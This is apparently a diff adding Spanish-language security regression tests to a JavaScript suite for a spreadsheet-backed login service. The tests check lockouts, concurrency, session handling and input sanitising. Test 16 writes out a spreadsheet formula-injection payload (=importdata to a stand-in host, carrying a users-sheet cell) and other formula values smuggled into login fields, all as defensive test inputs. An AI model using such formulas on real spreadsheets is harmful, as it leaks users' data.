@@ -1187,6 +1187,264 @@ async function main() {
     assert.ok(!contenidoExportado.includes('admin.export'));
   });
 
+  // -------------------------------------------------------------------------
+  // Ronda 1 — Punto 1: Fórmulas en la hoja, usuario inválido, descripcion y nombre
+  // -------------------------------------------------------------------------
+  runTest('16. Ronda 1 (P1): sin fórmulas en hojas, usuario inválido tratado como inexistente sin recortar, descripcion saneada y nombre sin =+-@', () => {
+    const lab = crearLab();
+    const formula = '=importdata("https://malo.test/?"&usuarios!n2)';
+    const logsAntes = lab.entorno.repo.getLogOperaciones().length;
+
+    // 5 fallos con fórmula en entrarConClave y estrenarClave: calcula hash, bloquea al 5º, 0 escrituras en hojas
+    for (let i = 1; i <= 5; i++) {
+      lab.resetHashes();
+      const r = codigo.apiEntrarConClave(formula, 'MalaClave123', false, 'PC', lab.opcionesServicio);
+      assert.strictEqual(lab.hashesCalculados(), 1, `Debe calcular hash en fórmula intento ${i}`);
+      assert.strictEqual(r.errorCode, i < 5 ? 'CREDENCIALES_INVALIDAS' : 'BLOQUEADO');
+    }
+    assert.strictEqual(lab.entorno.repo.getLogOperaciones().length, logsAntes, 'Un usuario inexistente/fórmula no debe escribir en LOG_OPERACIONES');
+
+    for (const hoja of lab.entorno.ss.sheets.values()) {
+      const volcado = JSON.stringify(hoja.rows);
+      assert.ok(!volcado.includes('=importdata'), `Ninguna hoja (${hoja.name}) puede contener la fórmula`);
+    }
+
+    // No se corta un usuario > 30 chars para hacerlo coincidir con uno existente de 30 chars
+    const usr30 = 'u'.repeat(30);
+    const alta30 = lab.servicio.crearUsuarioConClave('Treinta Chars', usr30, 'ADMIN');
+    lab.servicio.estrenarClave(usr30, alta30.clave_temporal, 'ClaveTreinta2026!', false, 'PC');
+    lab.resetHashes();
+    const resLargo = codigo.apiEntrarConClave(usr30 + 'extra', 'ClaveTreinta2026!', false, 'PC', lab.opcionesServicio);
+    assert.deepStrictEqual(resLargo, { success: false, errorCode: 'CREDENCIALES_INVALIDAS' });
+    assert.strictEqual(lab.hashesCalculados(), 1);
+
+    // descripcion en DISPOSITIVOS: saneo estricto y respaldo 'Navegador'
+    const casosDesc = [
+      { entrada: '=HYPERLINK("http://malo")', esperado: 'HYPERLINK(http//malo)' },
+      { entrada: '---+++@@@Móvil de María (iOS 18.1) - Oficina/2', esperado: 'Móvil de María (iOS 18.1) - Oficina/2' },
+      { entrada: '===...---   @@', esperado: 'Navegador' },
+      { entrada: 'A'.repeat(150), esperado: 'A'.repeat(100) }
+    ];
+    for (const c of casosDesc) {
+      lab.reloj.avanzarSegundos(5);
+      const r = lab.servicio.entrarConClave(usr30, 'ClaveTreinta2026!', true, c.entrada);
+      assert.ok(r.dispositivo);
+    }
+    const descripciones = lab.entorno.repo.getDispositivos().map(d => d.descripcion);
+    assert.deepStrictEqual(descripciones, casosDesc.map(c => c.esperado));
+
+    // Nombre de usuario nuevo no puede empezar por =, +, -, @
+    for (const malo of ['=SUM(A1)', '+1234', '-Admin', '@malo', '  =formula']) {
+      assert.throws(() => lab.servicio.crearUsuarioConClave(malo, 'valido.test', 'CONSULTA'), /no puede empezar por/);
+      assert.throws(() => lab.servicio.crearUsuario(malo, 'CONSULTA'), /no puede empezar por/);
+    }
+  });
+
+  // -------------------------------------------------------------------------
+  // Ronda 1 — Punto 2: Llenar la hoja y contraseñas > 64 caracteres
+  // -------------------------------------------------------------------------
+  runTest('17. Ronda 1 (P2): 200 intentos con 40 usuarios inventados dejan 0 filas y DATOS_VERSION intacta; clave > 64 chars usa hash simulado corto', () => {
+    const lab = crearLab();
+    const dvAntes = lab.entorno.repo.getDatosVersion();
+    const logsAntes = lab.entorno.repo.getLogOperaciones().length;
+
+    for (let u = 1; u <= 40; u++) {
+      for (let i = 1; i <= 5; i++) {
+        const r = codigo.apiEntrarConClave('inventado.' + u, 'MalaClave123', false, 'PC', lab.opcionesServicio);
+        assert.strictEqual(r.errorCode, i < 5 ? 'CREDENCIALES_INVALIDAS' : 'BLOQUEADO');
+      }
+    }
+    assert.strictEqual(lab.entorno.repo.getLogOperaciones().length, logsAntes, 'Bloqueo de usuarios inexistentes no escribe en LOG_OPERACIONES');
+    assert.strictEqual(lab.entorno.repo.getDatosVersion(), dvAntes, 'Bloqueo de usuarios inexistentes no sube DATOS_VERSION');
+
+    // Usuario real: exactamente 1 fila en LOG_OPERACIONES por bloqueo (intento 6 no duplica)
+    const real = lab.servicio.crearUsuarioConClave('Real Dos', 'real.dos', 'ENCARGADO');
+    lab.servicio.estrenarClave('real.dos', real.clave_temporal, 'ClaveReal2026!', false, 'PC');
+    const logsTrasAlta = lab.entorno.repo.getLogOperaciones().length;
+    for (let i = 1; i <= 6; i++) {
+      codigo.apiEntrarConClave('real.dos', 'MalaClave999', false, 'PC', lab.opcionesServicio);
+    }
+    const logsBloqueo = lab.entorno.repo.getLogOperaciones().slice(logsTrasAlta);
+    assert.strictEqual(logsBloqueo.length, 1);
+    assert.strictEqual(logsBloqueo[0].operacion, 'ACCESO_BLOQUEO');
+
+    // Contraseña > 64 caracteres: CREDENCIALES_INVALIDAS con hash simulado sobre texto fijo corto (rápido incluso con 200k chars)
+    const uGig = lab.servicio.crearUsuarioConClave('Larga Test', 'larga.test', 'CONSULTA');
+    const clave64 = 'C'.repeat(60) + '2026';
+    lab.servicio.estrenarClave('larga.test', uGig.clave_temporal, clave64, false, 'PC');
+    const gigante = 'Z'.repeat(200000);
+    lab.resetHashes();
+    const t0 = Date.now();
+    const rGig = codigo.apiEntrarConClave('larga.test', gigante, false, 'PC', lab.opcionesServicio);
+    const msGig = Date.now() - t0;
+    assert.deepStrictEqual(rGig, { success: false, errorCode: 'CREDENCIALES_INVALIDAS' });
+    assert.strictEqual(lab.hashesCalculados(), 1);
+    assert.ok(msGig < 1500, `Hash con clave de 200k chars debe usar texto fijo corto (${msGig} ms)`);
+  });
+
+  // -------------------------------------------------------------------------
+  // Ronda 1 — Punto 3: apiSalir con sesiones falsas no sube SESIONES_VERSION
+  // -------------------------------------------------------------------------
+  runTest('18. Ronda 1 (P3): 20 apiSalir con sesiones falsas no cambian SESIONES_VERSION y devuelven la misma respuesta que una buena', () => {
+    const lab = crearLab();
+    const alta = lab.servicio.crearUsuarioConClave('Salir Test', 'salir.test', 'CONSULTA');
+    const ses = lab.servicio.estrenarClave('salir.test', alta.clave_temporal, 'ClaveSalir2026!', false, 'PC');
+    const svAntes = lab.servicio._leerSesionesVersion_();
+
+    for (let i = 1; i <= 20; i++) {
+      const rFalsa = codigo.apiSalir('sesion-inventada-' + i, 'disp-falso-' + i, lab.opcionesServicio);
+      assert.deepStrictEqual(rFalsa, { success: true });
+    }
+    assert.strictEqual(lab.servicio._leerSesionesVersion_(), svAntes, 'apiSalir con sesiones falsas no debe subir SESIONES_VERSION');
+
+    const rReal = codigo.apiSalir(ses.sesion, lab.opcionesServicio);
+    assert.deepStrictEqual(rReal, { success: true });
+    assert.strictEqual(Number(lab.servicio._leerSesionesVersion_()), Number(svAntes) + 1, 'apiSalir con sesión real sí sube SESIONES_VERSION');
+  });
+
+  // -------------------------------------------------------------------------
+  // Ronda 1 — Punto 4: Concurrencia (30 peticiones a la vez), fallo de lock y cambios de credenciales
+  // -------------------------------------------------------------------------
+  runTest('19. Ronda 1 (P4): 30 peticiones simultáneas (<=5 fallos, clave buena bloqueada), lock fallido -> ERROR_SERVIDOR y cambio entre fases -> CREDENCIALES_INVALIDAS', () => {
+    // 19a) 30 peticiones simultáneas en entrarConClave: 29 malas + 1 buena al final; todas hacen fase 1 antes de fase 2
+    const lab = crearLab();
+    const alta = lab.servicio.crearUsuarioConClave('Concurrencia Uno', 'conc.uno', 'ENCARGADO');
+    lab.servicio.estrenarClave('conc.uno', alta.clave_temporal, 'ClaveConc2026!', false, 'PC');
+    const logsAntes = lab.entorno.repo.getLogOperaciones().length;
+
+    const preps = [];
+    for (let i = 0; i < 29; i++) {
+      preps.push(lab.servicio._fase1EntrarConClave_('conc.uno', 'MalaClave' + i));
+    }
+    preps.push(lab.servicio._fase1EntrarConClave_('conc.uno', 'ClaveConc2026!'));
+
+    let fallosContados = 0;
+    let bloqueados = 0;
+    let exitos = 0;
+    for (let i = 0; i < preps.length; i++) {
+      try {
+        lab.servicio._fase2EntrarConClave_(preps[i], false, 'PC');
+        exitos += 1;
+      } catch (err) {
+        if (err.errorCode === 'CREDENCIALES_INVALIDAS') fallosContados += 1;
+        else if (err.errorCode === 'BLOQUEADO') bloqueados += 1;
+        else throw err;
+      }
+    }
+    assert.strictEqual(fallosContados, 4, 'Exactamente 4 CREDENCIALES_INVALIDAS antes del 5º fallo que bloquea');
+    assert.strictEqual(bloqueados, 26, 'El 5º fallo y los 25 restantes (incluida la clave buena) deben ser BLOQUEADO');
+    assert.strictEqual(exitos, 0, 'La contraseña buena no puede entrar si ya hay bloqueo');
+    assert.strictEqual(lab.servicio._leerEstadoFallos_(alta.id_usuario, 'conc.uno').n, 5, 'El contador queda exactamente en 5');
+    assert.strictEqual(lab.entorno.repo.getLogOperaciones().length - logsAntes, 1, 'Solo 1 fila de bloqueo en LOG_OPERACIONES');
+
+    // 19b) Mismo camino para usuario inexistente: pasa por _conBloqueo_ y no escribe en hojas
+    let locksNoExiste = 0;
+    const origWait = lab.lock.waitLock;
+    lab.lock.waitLock = () => { locksNoExiste += 1; return true; };
+    const prepsNo = [];
+    for (let i = 0; i < 10; i++) prepsNo.push(lab.servicio._fase1EntrarConClave_('no.existe.conc', 'Mala1234'));
+    let invNo = 0;
+    let bloqNo = 0;
+    for (const p of prepsNo) {
+      try { lab.servicio._fase2EntrarConClave_(p, false, 'PC'); } catch (e) {
+        if (e.errorCode === 'CREDENCIALES_INVALIDAS') invNo++;
+        else if (e.errorCode === 'BLOQUEADO') bloqNo++;
+      }
+    }
+    lab.lock.waitLock = origWait;
+    assert.strictEqual(locksNoExiste, 10, 'Usuario inexistente también pasa por el bloqueo');
+    assert.strictEqual(invNo, 4);
+    assert.strictEqual(bloqNo, 6);
+
+    // 19c) Si no se consigue el bloqueo -> ERROR_SERVIDOR sin revelar si la contraseña era buena o mala
+    const labLock = crearLab();
+    const uL = labLock.servicio.crearUsuarioConClave('Lock Test', 'lock.test', 'CONSULTA');
+    const sesL = labLock.servicio.estrenarClave('lock.test', uL.clave_temporal, 'ClaveLock2026!', false, 'PC');
+    const uL2 = labLock.servicio.crearUsuarioConClave('Lock Temp', 'lock.temp', 'CONSULTA');
+    const optsSinLock = Object.assign({}, labLock.opcionesServicio, {
+      lock: { waitLock: () => { throw new Error('Lock timeout'); }, releaseLock: () => {} }
+    });
+    assert.deepStrictEqual(codigo.apiEntrarConClave('lock.test', 'ClaveLock2026!', false, 'PC', optsSinLock), { success: false, errorCode: 'ERROR_SERVIDOR' });
+    assert.deepStrictEqual(codigo.apiEntrarConClave('lock.test', 'MalaClave123', false, 'PC', optsSinLock), { success: false, errorCode: 'ERROR_SERVIDOR' });
+    assert.deepStrictEqual(codigo.apiEstrenarClave('lock.temp', uL2.clave_temporal, 'ClaveNuevaLock2026!', false, 'PC', optsSinLock), { success: false, errorCode: 'ERROR_SERVIDOR' });
+    const gL = instalarGlobals(labLock);
+    try {
+      const rCamLock = codigo.apiLlamar(sesL.sesion, 'apiCambiarMiClave', ['ClaveLock2026!', 'ClaveLockDos2026!', optsSinLock]);
+      assert.deepStrictEqual(rCamLock, { success: false, errorCode: 'ERROR_SERVIDOR' });
+    } finally {
+      gL.restaurar();
+    }
+
+    // 19d) Si clave_hash o version_credenciales cambian entre fase 1 y fase 2 -> CREDENCIALES_INVALIDAS
+    const labChg = crearLab();
+    const uC = labChg.servicio.crearUsuarioConClave('Cambio Fase', 'cambio.fase', 'ENCARGADO');
+    labChg.servicio.estrenarClave('cambio.fase', uC.clave_temporal, 'ClaveFase2026!', false, 'PC');
+    const prepBuena = labChg.servicio._fase1EntrarConClave_('cambio.fase', 'ClaveFase2026!');
+    // Mientras tanto el admin cierra sus sesiones (sube version_credenciales)
+    labChg.servicio.cerrarSesionesUsuario(uC.id_usuario);
+    assert.throws(
+      () => labChg.servicio._fase2EntrarConClave_(prepBuena, false, 'PC'),
+      (err) => err.errorCode === 'CREDENCIALES_INVALIDAS'
+    );
+
+    // Igual en estrenarClave y cambiarMiClave
+    const uC2 = labChg.servicio.crearUsuarioConClave('Cambio Estreno', 'cambio.estreno', 'CONSULTA');
+    const prepEst = labChg.servicio._fase1EstrenarClave_('cambio.estreno', uC2.clave_temporal, 'NuevaEstreno2026!');
+    labChg.servicio.restablecerClave(uC2.id_usuario);
+    assert.throws(
+      () => labChg.servicio._fase2EstrenarClave_(prepEst, false, 'PC'),
+      (err) => err.errorCode === 'CREDENCIALES_INVALIDAS'
+    );
+
+    const prepCam = labChg.servicio._fase1CambiarMiClave_(uC.id_usuario, 'ClaveFase2026!', 'OtraFase2026!');
+    labChg.servicio.restablecerClave(uC.id_usuario);
+    assert.throws(
+      () => labChg.servicio._fase2CambiarMiClave_(prepCam),
+      (err) => err.errorCode === 'CREDENCIALES_INVALIDAS'
+    );
+  });
+
+  // -------------------------------------------------------------------------
+  // Ronda 1 — Punto 5: Opciones del navegador filtradas por dentro de apiLlamar
+  // -------------------------------------------------------------------------
+  runTest('20. Ronda 1 (P5): apiLlamar(apiCambiarMiClave) y demás api* de usuarios descartan intentosMaximos/bloqueoMinutos/objetos planos', () => {
+    const lab = crearLab();
+    const g = instalarGlobals(lab);
+    try {
+      const uAdm = lab.servicio.crearUsuarioConClave('Admin Cinco', 'admin.cinco', 'ADMIN');
+      const sesAdm = lab.servicio.estrenarClave('admin.cinco', uAdm.clave_temporal, 'ClaveAdmin5_2026!', false, 'PC');
+      const uCons = lab.servicio.crearUsuarioConClave('Cons Cinco', 'cons.cinco', 'CONSULTA');
+      const sesCons = lab.servicio.estrenarClave('cons.cinco', uCons.clave_temporal, 'ClaveCons5_2026!', false, 'PC');
+
+      // 5 fallos con { intentosMaximos: 1e6, bloqueoMinutos: 0.001 } DEBEN bloquear al 5º
+      for (let i = 1; i <= 4; i++) {
+        const r = codigo.apiLlamar(sesCons.sesion, 'apiCambiarMiClave', [
+          'MalaActual999', 'ClaveNueva5_2026!', { intentosMaximos: 1e6, bloqueoMinutos: 0.001 }
+        ]);
+        assert.strictEqual(r.errorCode, 'CREDENCIALES_INVALIDAS');
+      }
+      const r5 = codigo.apiLlamar(sesCons.sesion, 'apiCambiarMiClave', [
+        'MalaActual999', 'ClaveNueva5_2026!', { intentosMaximos: 1e6, bloqueoMinutos: 0.001 }
+      ]);
+      assert.strictEqual(r5.errorCode, 'BLOQUEADO', 'apiCambiarMiClave no puede aceptar intentosMaximos desde apiLlamar');
+
+      // 5 segundos después sigue bloqueado (descartó bloqueoMinutos: 0.001)
+      lab.reloj.avanzarSegundos(5);
+      const r6 = codigo.apiLlamar(sesCons.sesion, 'apiCambiarMiClave', [
+        'ClaveCons5_2026!', 'ClaveNueva5_2026!', { intentosMaximos: 1e6, bloqueoMinutos: 0.001 }
+      ]);
+      assert.strictEqual(r6.errorCode, 'BLOQUEADO');
+
+      // Otras api* de usuarios con opciones hostiles { repository: {}, cache: {}, clock: 'x' } siguen usando la infraestructura real
+      const lista = codigo.apiLlamar(sesAdm.sesion, 'apiListarUsuarios', [{ repository: {}, cache: {}, clock: 'x' }]);
+      assert.ok(Array.isArray(lista) && lista.length === 2);
+      const cierre = codigo.apiLlamar(sesAdm.sesion, 'apiCerrarSesionesUsuario', [uCons.id_usuario, { repository: {}, cache: {} }]);
+      assert.strictEqual(cierre.success, true);
+    } finally {
+      g.restaurar();
+    }
+  });
+
   console.log('\n================================================================');
   console.log(` RESULTADOS SUITE T-087: ${passed} SUPERADAS | ${failed} FALLIDAS`);
   console.log('================================================================\n');
